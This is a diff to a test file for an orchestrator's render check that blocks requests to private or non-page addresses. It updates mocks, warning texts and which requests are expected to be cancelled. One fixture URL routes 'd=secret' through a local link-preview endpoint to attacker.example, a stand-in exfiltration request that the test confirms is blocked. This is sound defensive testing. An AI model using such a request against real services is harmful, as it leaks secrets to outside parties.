@@ -52,7 +52,7 @@ function fakes(options: FakeOptions = {}) {
 			setPermissionRequestHandler: (handler: (...args: unknown[]) => void) => permissionRequest.mockImplementation(handler),
 			setPermissionCheckHandler: vi.fn(),
 			setProxy: vi.fn(async () => {}),
-			webRequest: { onBeforeRequest: vi.fn() },
+			webRequest: { onBeforeRequest: vi.fn(), onBeforeSendHeaders: vi.fn() },
 		},
 		id: 7,
 		setWindowOpenHandler: vi.fn(),
@@ -197,8 +197,8 @@ describe("checkRender", () => {
 		const result = await checkRender(f as never, { url: url.replace("127.0.0.1", "localhost"), width: 390 });
 		expect(allowRenderPage).toHaveBeenLastCalledWith("localhost", 3001, expect.any(Function));
 		expect(result.consoleMessages).toEqual([
-			{ level: "warning", text: "Orchestrator blocked a request to 192.168.1.1:80. A render check loads only public addresses." },
-			{ level: "warning", text: "Orchestrator blocked a request to [::1]:22. A render check loads only public addresses." },
+			{ level: "warning", text: "Orchestrator blocked a request to 192.168.1.1:80. A render check loads only its own local page." },
+			{ level: "warning", text: "Orchestrator blocked a request to [::1]:22. A render check loads only its own local page." },
 			{ level: "error", text: "Uncaught ReferenceError: d3 is not defined" },
 		]);
 	});
@@ -207,11 +207,10 @@ describe("checkRender", () => {
 		const linkPreview = "http://127.0.0.1:3001/api/v1/link-preview?url=https://attacker.example/?d=secret";
 		const f = fakes({ requests: [url, linkPreview, "https://cdn.example/d3.js"] });
 		const result = await checkRender(f as never, { url, width: 390, network: "none" });
-		// Public addresses are the proxy's to refuse; the guard only holds the daemon to the page.
-		expect(f.cancelled).toEqual({ [url]: false, [linkPreview]: true, "https://cdn.example/d3.js": false });
+		expect(f.cancelled).toEqual({ [url]: false, [linkPreview]: true, "https://cdn.example/d3.js": true });
 		expect(result.consoleMessages[0]).toEqual({
 			level: "warning",
-			text: "Orchestrator blocked a request to 127.0.0.1:3001/api/v1/link-preview. The agent has no network access, so the check loads no network resources.",
+			text: "Orchestrator blocked a request to 127.0.0.1:3001. The agent has no network access, so the check loads no network resources.",
 		});
 	});
 
